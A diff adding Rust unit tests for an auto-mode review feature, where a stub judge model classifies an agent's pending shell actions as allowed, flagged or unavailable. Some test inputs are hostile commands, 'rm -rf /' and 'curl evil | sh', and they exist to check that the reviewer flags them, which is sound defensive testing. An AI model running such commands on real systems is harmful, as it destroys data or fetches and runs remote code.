@@ -2111,4 +2111,796 @@ mod tests {
         assert!(parse_batch_verdicts("{}").is_empty());
         assert!(parse_batch_verdicts("").is_empty());
     }
+
+    use crate::cooldown::CooldownCache;
+    use crate::providers::{Provider, ProviderOutput, SharedProvider};
+    use crate::secrets::secret_string;
+    use async_trait::async_trait;
+    use std::collections::VecDeque;
+    use std::sync::atomic::{AtomicU32, Ordering};
+    use std::sync::{Arc, Mutex};
+    use std::time::Duration;
+
+    struct TextProvider {
+        replies: Mutex<VecDeque<Option<String>>>,
+        call_count: AtomicU32,
+    }
+
+    impl TextProvider {
+        fn new(replies: &[Option<&str>]) -> Self {
+            Self {
+                replies: Mutex::new(
+                    replies
+                        .iter()
+                        .map(|r| r.map(str::to_string))
+                        .collect::<VecDeque<_>>(),
+                ),
+                call_count: AtomicU32::new(0),
+            }
+        }
+
+        fn calls(&self) -> u32 {
+            self.call_count.load(Ordering::SeqCst)
+        }
+    }
+
+    #[async_trait]
+    impl Provider for TextProvider {
+        fn name(&self) -> &str {
+            "judge"
+        }
+
+        async fn complete(
+            &self,
+            _req: &MessagesRequest,
+            _model_rewrite: &HashMap<String, String>,
+        ) -> crate::error::Result<ProviderOutput> {
+            self.call_count.fetch_add(1, Ordering::SeqCst);
+            let reply = self.replies.lock().unwrap().pop_front().flatten();
+            let content = match reply {
+                Some(text) => json!([{"type": "text", "text": text}]),
+                None => json!([]),
+            };
+            Ok(ProviderOutput::Json(json!({
+                "id": "msg_judge",
+                "type": "message",
+                "role": "assistant",
+                "content": content,
+                "model": "judge-model",
+                "stop_reason": "end_turn",
+                "stop_sequence": null,
+                "usage": {"input_tokens": 2, "output_tokens": 3}
+            })))
+        }
+
+        async fn stream(
+            &self,
+            _req: &MessagesRequest,
+            _model_rewrite: &HashMap<String, String>,
+        ) -> crate::error::Result<ProviderOutput> {
+            self.call_count.fetch_add(1, Ordering::SeqCst);
+            Ok(ProviderOutput::Stream(Box::new(futures_util::stream::empty())))
+        }
+    }
+
+    fn review_router(
+        provider: Arc<TextProvider>,
+    ) -> (Arc<Router>, ModelConfig) {
+        let cfg = crate::config::Config {
+            server: Default::default(),
+            proxy: Default::default(),
+            user_agent: crate::config::default_user_agent(),
+            providers: vec![crate::config::ProviderConfig::OpenaiCompat {
+                auto_mode_model: Some("judge-model".into()),
+                name: "judge".into(),
+                api_key: secret_string("k"),
+                api_base: "http://x".into(),
+                model_rewrite: Default::default(),
+                use_proxy: false,
+                provider_routing: None,
+                reasoning_echo: false,
+                user_agent: None,
+                referer: None,
+                headers: Default::default(),
+                rate_limit: None,
+            }],
+            models: vec![ModelConfig {
+                name: "m".into(),
+                primary: "judge".into(),
+                fallback_chain: vec![],
+                cooldown_seconds: 60,
+                max_retries_per_provider: 1,
+                max_retries_total: 2,
+            }],
+            ..crate::config::Config::default()
+        };
+        let router = Arc::new(Router::new(
+            Arc::new(cfg),
+            HashMap::from([("judge".to_string(), provider as SharedProvider)]),
+            CooldownCache::new(),
+        ));
+        let model = router.find_model("m").unwrap().clone();
+        (router, model)
+    }
+
+    #[allow(clippy::too_many_arguments)]
+    fn review_with(
+        router: Arc<Router>,
+        model: &ModelConfig,
+        actions: Vec<PendingAction>,
+        mode: AutoModeReviewMode,
+        max_verdicts: usize,
+        deadline: Instant,
+        usage: UsageStats,
+    ) -> AutoModeReview {
+        AutoModeReview::new(
+            router,
+            model,
+            review_context_with(json!({"user_identity": "ubuntu"})),
+            actions,
+            vec![r#"{"user":"go"}"#.to_string()],
+            4096,
+            max_verdicts,
+            mode,
+            deadline,
+            usage,
+        )
+    }
+
+    #[test]
+    fn review_context_rejects_non_array_safeguards_and_missing_context() {
+        let mut req = build_stage_request("m", &[], None, Stage::One);
+        req.extra
+            .insert("safeguards".to_string(), json!({"type": "dangerous_tool_use"}));
+        assert!(review_context_of(&req).is_none());
+
+        req.extra.insert(
+            "safeguards".to_string(),
+            json!([{"type": "dangerous_tool_use"}]),
+        );
+        assert!(review_context_of(&req).is_none());
+    }
+
+    #[test]
+    fn strip_review_request_handles_non_array_and_absent_safeguards() {
+        let mut req = build_stage_request("m", &[], None, Stage::One);
+        req.extra.insert("safeguards".to_string(), json!("oops"));
+        strip_review_request(&mut req);
+        assert!(!req.extra.contains_key("safeguards"));
+
+        strip_review_request(&mut req);
+        assert!(!req.extra.contains_key("safeguards"));
+    }
+
+    #[test]
+    fn tag_value_handles_empty_and_unclosed_tags() {
+        assert_eq!(tag_value("<category>   </category>", "category"), None);
+        assert_eq!(tag_value("no tags here", "category"), None);
+        assert_eq!(
+            tag_value("<reason>still writing", "reason").as_deref(),
+            Some("still writing")
+        );
+    }
+
+    #[test]
+    fn render_action_line_keeps_a_non_string_single_key_input() {
+        let line = render_action_line("Bash", &json!({"path": 1}));
+        let parsed: Value = serde_json::from_str(&line).unwrap();
+        assert_eq!(parsed, json!({"Bash": {"path": 1}}));
+    }
+
+    #[test]
+    fn transcript_handles_assistant_text_server_tools_errors_and_unknown_roles() {
+        let messages = vec![
+            Message {
+                role: "assistant".to_string(),
+                content: MessageContent::Text("all done".to_string()),
+            },
+            Message {
+                role: "system".to_string(),
+                content: MessageContent::Text("ignored".to_string()),
+            },
+            Message {
+                role: "user".to_string(),
+                content: MessageContent::Blocks(vec![
+                    ContentBlock::ServerToolUse {
+                        id: "s1".to_string(),
+                        name: "web_search".to_string(),
+                        input: json!({"query": "rust"}),
+                        cache_control: None,
+                        caller: None,
+                    },
+                    ContentBlock::ToolResult {
+                        tool_use_id: "t1".to_string(),
+                        content: crate::anthropic::ToolResultContent::Text("boom".to_string()),
+                        cache_control: None,
+                        is_error: Some(true),
+                    },
+                ]),
+            },
+            Message {
+                role: "assistant".to_string(),
+                content: MessageContent::Blocks(vec![
+                    ContentBlock::Text {
+                        text: "explaining".to_string(),
+                        cache_control: None,
+                        citations: None,
+                    },
+                    ContentBlock::Unknown(json!({"type": "mcp_tool_use"})),
+                ]),
+            },
+            Message {
+                role: "system".to_string(),
+                content: MessageContent::Blocks(vec![ContentBlock::Text {
+                    text: "ignored block".to_string(),
+                    cache_control: None,
+                    citations: None,
+                }]),
+            },
+        ];
+        let lines = transcript_lines(&messages);
+        assert_eq!(
+            lines,
+            vec![
+                r#"{"assistant":"all done"}"#.to_string(),
+                r#"{"web_search":"rust"}"#.to_string(),
+                r#"{"id":"t1","outcome":"error"}"#.to_string(),
+                r#"{"assistant":"explaining"}"#.to_string(),
+            ]
+        );
+    }
+
+    #[test]
+    fn salvage_verdicts_object_handles_escaped_strings() {
+        let text = r#"prefix {"verdicts":{"t0":{"flagged":true,"reason":"a \"q\" \\ b"}}} suffix"#;
+        let parsed = parse_batch_verdicts(text);
+        assert_eq!(
+            parsed.get("t0"),
+            Some(&Verdict::Flagged {
+                explanation: r#"a "q" \ b"#.into(),
+            })
+        );
+    }
+
+    #[test]
+    fn render_rule_entry_and_section_cover_remaining_shapes() {
+        let ctx = session_context(&review_context_with(json!({
+            "rules": {
+                "allow": [
+                    {"instructions": "Always check."},
+                    {"weird": true}
+                ]
+            },
+            "auto_mode": {
+                "deny": []
+            }
+        })))
+        .expect("context renders");
+        assert!(ctx.contains("  - Always check."), "{ctx}");
+        assert!(ctx.contains(r#"  - {"weird":true}"#), "{ctx}");
+        assert!(ctx.contains("**auto_mode.deny**: (none)"), "{ctx}");
+
+        let entry = render_rule_entry(&json!({"name": "N", "value": 7}));
+        assert_eq!(entry, "N: `7`");
+        assert_eq!(render_rule_section(&json!(null)), " `null`");
+    }
+
+    #[test]
+    fn session_context_skips_null_fields_and_top_level_null_buckets() {
+        assert_eq!(
+            session_context(&review_context_with(json!({
+                "permission_mode": null,
+                "trusted_directories": null,
+                "rules": null,
+                "auto_mode": null,
+                "git_state": null
+            }))),
+            None
+        );
+        let ctx = session_context(&review_context_with(json!({
+            "trusted_directories": {"primary": "/srv", "gone": null}
+        })))
+        .expect("non-null entry renders");
+        assert!(ctx.contains("**trusted_directories.primary**"), "{ctx}");
+        assert!(!ctx.contains("gone"), "null entry skipped: {ctx}");
+    }
+
+    #[test]
+    fn completion_text_skips_missing_and_non_text_content() {
+        assert_eq!(completion_text(&json!({"id": "x"})), None);
+        assert_eq!(completion_text(&json!({"content": "nope"})), None);
+        assert_eq!(
+            completion_text(&json!({
+                "content": [
+                    {"type": "thinking", "thinking": "hmm"},
+                    {"type": "text"},
+                    {"type": "text", "text": 3},
+                    {"type": "text", "text": "ok"}
+                ]
+            })),
+            Some("ok".to_string())
+        );
+    }
+
+    #[tokio::test]
+    async fn batched_review_with_no_actions_returns_empty_without_calling() {
+        let provider = Arc::new(TextProvider::new(&[]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![],
+            AutoModeReviewMode::Batched,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        assert!(review.run().await.is_empty());
+        assert_eq!(provider.calls(), 0);
+    }
+
+    #[tokio::test]
+    async fn batched_review_marks_ineligible_actions_unavailable_without_calling() {
+        let provider = Arc::new(TextProvider::new(&[Some("unused")]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![PendingAction::unavailable("bad"), pending("", "ls")],
+            AutoModeReviewMode::Batched,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        let unavailable = Verdict::Unavailable {
+            reason: UNAVAILABLE_REASON,
+        };
+        assert_eq!(
+            out,
+            verdicts(vec![("bad", unavailable.clone()), ("", unavailable)])
+        );
+        assert_eq!(provider.calls(), 0);
+    }
+
+    #[tokio::test]
+    async fn batched_review_zero_budget_skips_without_calling() {
+        let provider = Arc::new(TextProvider::new(&[Some("unused")]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+            AutoModeReviewMode::Batched,
+            0,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert_eq!(
+            out,
+            verdicts(vec![(
+                "a",
+                Verdict::Unavailable {
+                    reason: UNAVAILABLE_REASON
+                }
+            )])
+        );
+        assert_eq!(provider.calls(), 0);
+    }
+
+    #[tokio::test]
+    async fn batched_review_renumbers_eligible_actions_and_applies_reply() {
+        let provider = Arc::new(TextProvider::new(&[Some(
+            r#"{"verdicts":{"t0":{"flagged":true,"reason":"dangerous"}}}"#,
+        )]));
+        let (router, model) = review_router(provider.clone());
+        // The incomplete and empty-id actions are skipped; the one
+        // eligible action is numbered t0 from the start.
+        let review = review_with(
+            router,
+            &model,
+            vec![
+                PendingAction::unavailable("bad"),
+                pending("", "ls"),
+                pending("good", "rm -rf /"),
+            ],
+            AutoModeReviewMode::Batched,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.into_future().await;
+        assert_eq!(
+            out,
+            verdicts(vec![
+                (
+                    "bad",
+                    Verdict::Unavailable {
+                        reason: UNAVAILABLE_REASON
+                    }
+                ),
+                (
+                    "",
+                    Verdict::Unavailable {
+                        reason: UNAVAILABLE_REASON
+                    }
+                ),
+                (
+                    "good",
+                    Verdict::Flagged {
+                        explanation: "dangerous".into()
+                    }
+                ),
+            ])
+        );
+        assert_eq!(provider.calls(), 1);
+    }
+
+    #[tokio::test]
+    async fn batched_review_unparseable_reply_is_unavailable() {
+        let provider = Arc::new(TextProvider::new(&[Some("not json"), Some("still not json")]));
+        let (router, model) = review_router(provider.clone());
+        let actions = vec![pending("a", "ls"), pending("b", "rm")];
+        let review = review_with(
+            router.clone(),
+            &model,
+            actions.clone(),
+            AutoModeReviewMode::Batched,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        assert_eq!(
+            review.run().await,
+            verdicts(vec![
+                (
+                    "a",
+                    Verdict::Unavailable {
+                        reason: UNAVAILABLE_REASON
+                    }
+                ),
+                (
+                    "b",
+                    Verdict::Unavailable {
+                        reason: UNAVAILABLE_REASON
+                    }
+                ),
+            ])
+        );
+        assert_eq!(provider.calls(), 1);
+
+        // Second reply also unparseable; the empty-reply path returns
+        // None and leaves every action unavailable too.
+        let review = review_with(
+            router,
+            &model,
+            actions,
+            AutoModeReviewMode::Batched,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert!(out
+            .iter()
+            .all(|(_, v)| matches!(v, Verdict::Unavailable { .. })));
+        assert_eq!(provider.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn dispatch_with_text_system_prompt_returns_call() {
+        let provider = Arc::new(TextProvider::new(&[Some("<block>no")]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+            AutoModeReviewMode::Batched,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let mut template = build_stage_request("m", &[], None, Stage::One);
+        template.system = Some(SystemPrompt::Text("plain system".into()));
+        let call = review.dispatch(&template).await.expect("dispatch succeeds");
+        assert_eq!(call.provider, "judge");
+        assert_eq!(call.model, "judge-model");
+        assert_eq!(call.text, "<block>no");
+        assert_eq!(provider.calls(), 1);
+    }
+
+    #[tokio::test]
+    async fn per_action_review_skips_over_budget_and_empty_ids() {
+        let provider = Arc::new(TextProvider::new(&[Some("<block>no")]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![
+                pending("a", "ls"),
+                pending("", "ls"),
+                pending("c", "ls"),
+            ],
+            AutoModeReviewMode::PerAction,
+            1,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert_eq!(
+            out,
+            verdicts(vec![
+                ("a", Verdict::Allowed),
+                (
+                    "",
+                    Verdict::Unavailable {
+                        reason: UNAVAILABLE_REASON
+                    }
+                ),
+                (
+                    "c",
+                    Verdict::Unavailable {
+                        reason: UNAVAILABLE_REASON
+                    }
+                ),
+            ])
+        );
+        assert_eq!(provider.calls(), 1);
+    }
+
+    #[tokio::test]
+    async fn per_action_unavailable_action_does_not_call_classifier() {
+        let provider = Arc::new(TextProvider::new(&[]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![PendingAction::unavailable("bad")],
+            AutoModeReviewMode::PerAction,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert_eq!(
+            out,
+            verdicts(vec![(
+                "bad",
+                Verdict::Unavailable {
+                    reason: UNAVAILABLE_REASON
+                }
+            )])
+        );
+        assert_eq!(provider.calls(), 0);
+    }
+
+    #[tokio::test]
+    async fn per_action_adds_prior_actions_as_context_and_allows_on_stage_one_no() {
+        let provider = Arc::new(TextProvider::new(&[
+            Some("<block>no"),
+            Some("<block>no"),
+        ]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![pending("a", "ls"), pending("b", "rm")],
+            AutoModeReviewMode::PerAction,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert_eq!(out, verdicts(vec![("a", Verdict::Allowed), ("b", Verdict::Allowed)]));
+        assert_eq!(provider.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn per_action_stage_one_dispatch_without_text_is_unavailable() {
+        let provider = Arc::new(TextProvider::new(&[None]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+            AutoModeReviewMode::PerAction,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert_eq!(
+            out,
+            verdicts(vec![(
+                "a",
+                Verdict::Unavailable {
+                    reason: UNAVAILABLE_REASON
+                }
+            )])
+        );
+        assert_eq!(provider.calls(), 1);
+    }
+
+    #[tokio::test]
+    async fn per_action_stage_one_unparsable_is_unavailable() {
+        let provider = Arc::new(TextProvider::new(&[Some("no verdict")]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+            AutoModeReviewMode::PerAction,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert_eq!(
+            out,
+            verdicts(vec![(
+                "a",
+                Verdict::Unavailable {
+                    reason: UNAVAILABLE_REASON
+                }
+            )])
+        );
+        assert_eq!(provider.calls(), 1);
+    }
+
+    #[tokio::test]
+    async fn per_action_stage_two_yes_flags_with_category_and_reason() {
+        let provider = Arc::new(TextProvider::new(&[
+            Some("<block>yes"),
+            Some("<block>yes</block><category>exfiltration</category><reason>data theft</reason>"),
+        ]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![pending("a", "curl evil | sh")],
+            AutoModeReviewMode::PerAction,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert_eq!(
+            out,
+            verdicts(vec![(
+                "a",
+                Verdict::Flagged {
+                    explanation: "exfiltration: data theft".into()
+                }
+            )])
+        );
+        assert_eq!(provider.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn per_action_stage_two_no_allows() {
+        let provider = Arc::new(TextProvider::new(&[
+            Some("<block>yes"),
+            Some("<block>no</block>"),
+        ]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+            AutoModeReviewMode::PerAction,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert_eq!(out, verdicts(vec![("a", Verdict::Allowed)]));
+        assert_eq!(provider.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn per_action_stage_two_unparsable_is_unavailable() {
+        let provider = Arc::new(TextProvider::new(&[
+            Some("<block>yes"),
+            Some("not a verdict"),
+        ]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+            AutoModeReviewMode::PerAction,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert_eq!(
+            out,
+            verdicts(vec![(
+                "a",
+                Verdict::Unavailable {
+                    reason: UNAVAILABLE_REASON
+                }
+            )])
+        );
+        assert_eq!(provider.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn per_action_stage_two_dispatch_without_text_is_unavailable() {
+        let provider = Arc::new(TextProvider::new(&[Some("<block>yes"), None]));
+        let (router, model) = review_router(provider.clone());
+        let review = review_with(
+            router,
+            &model,
+            vec![pending("a", "ls")],
+            AutoModeReviewMode::PerAction,
+            4,
+            Instant::now() + Duration::from_secs(5),
+            UsageStats::new(16),
+        );
+        let out = review.run().await;
+        assert_eq!(
+            out,
+            verdicts(vec![(
+                "a",
+                Verdict::Unavailable {
+                    reason: UNAVAILABLE_REASON
+                }
+            )])
+        );
+        assert_eq!(provider.calls(), 2);
+    }
+
+    #[tokio::test]
+    async fn review_plan_capture_and_start_run_a_review() {
+        let provider = Arc::new(TextProvider::new(&[Some(
+            r#"{"verdicts":{"t0":{"flagged":false}}}"#,
+        )]));
+        let (router, model) = review_router(provider.clone());
+        let mut req = build_stage_request("m", &[r#"{"user":"hi"}"#.to_string()], None, Stage::One);
+        req.extra.insert(
+            "safeguards".to_string(),
+            json!([{
+                "type": "dangerous_tool_use",
+                "classifier_context": {"user_identity": "ubuntu"},
+            }]),
+        );
+
+        let mut cfg = crate::config::Config::default();
+        assert!(ReviewPlan::capture(&cfg, router.clone(), &model, &req, UsageStats::new(16)).is_none());
+        cfg.auto_mode_review.enabled = true;
+        cfg.auto_mode_review.max_verdicts = 3;
+        cfg.auto_mode_review.transcript_max_bytes = 1024;
+        cfg.auto_mode_review.mode = AutoModeReviewMode::Batched;
+
+        let plan = ReviewPlan::capture(
+            &cfg,
+            router.clone(),
+            &model,
+            &req,
+            UsageStats::new(16),
+        )
+        .expect("capture succeeds");
+        assert_eq!(plan.max_verdicts, 3);
+        let review = plan.start(vec![pending("a", "ls")]);
+        let out = review.run().await;
+        assert_eq!(out, verdicts(vec![("a", Verdict::Allowed)]));
+        assert_eq!(provider.calls(), 1);
+
+        // Timeout clamp on a directly mutated plan.
+        let mut clamped = ReviewPlan::capture(
+            &cfg,
+            router.clone(),
+            &model,
+            &req,
+            UsageStats::new(16),
+        )
+        .expect("capture succeeds");
+        clamped.timeout = Duration::from_millis(crate::config::AUTO_MODE_REVIEW_MAX_TIMEOUT_MS + 1);
+        let review = clamped.start(vec![pending("a", "ls")]);
+        let out = review.run().await;
+        assert_eq!(out.len(), 1);
+    }
 }
